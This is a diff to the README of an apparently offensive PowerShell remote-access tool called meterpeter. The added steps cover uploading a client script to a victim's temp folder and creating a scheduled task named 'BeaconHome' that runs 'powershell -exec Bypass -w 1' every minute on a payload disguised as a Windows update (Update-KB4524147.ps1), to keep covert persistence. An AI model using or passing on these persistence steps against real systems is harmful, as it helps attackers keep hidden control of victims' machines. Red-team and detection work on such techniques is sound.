@@ -80,7 +80,23 @@ on is machines without looking suspicious, that's the reason why we tend to comp
     - **Remark:** **[`Schtasks.exe`](https://docs.microsoft.com/en-us/windows/win32/taskschd/schtasks)** in some systems its configurated to **NOT** run tasks under battery usage.<br />
 ![err](https://user-images.githubusercontent.com/23490060/88999706-3070c380-d2ed-11ea-88af-2567ef85967d.png)<br /><br />
 
-1º - **`:meterpeter> upload`**<= Use meterpeter upload function.<br />
+1º - Use **`:meterpeter> upload`** to upload the Client.ps1 to remote $env:TMP directory.<br />
+![1](https://user-images.githubusercontent.com/23490060/89056063-54ff8680-d353-11ea-9899-2bfedaf03ea4.png)<br /><br />
+
+2º - Use **`:meterpeter:Adv:Task> create`** to create a task to exec our Client.ps1<br />
+```
+Syntax:
+
+    - Input TaskName to create: BeaconHome (TaskName to be Created.)
+    - Input Interval (in minuts): 1 (beacon Home with 1 minute of interval.)
+    - Task Duration (from 1 TO 9 Hours): 1 (Remote Task duration.)
+    - Input Command|Binary Path: powershell -exec Bypass -w 1 -File $env:TMP\Update-KB4524147.ps1 (execute command)
+```
+![2](https://user-images.githubusercontent.com/23490060/89056372-d3f4bf00-d353-11ea-8241-36d20e24cc15.png)
+
+
+
+
 2º - **` - Upload Local File: Update-KB4524147.ps1`**<= upload Client.ps1 to TMP folder<br /><br />
 
 3º - **`:meterpeter:Adv:Task> create`**<= Create a new remote task.<br />
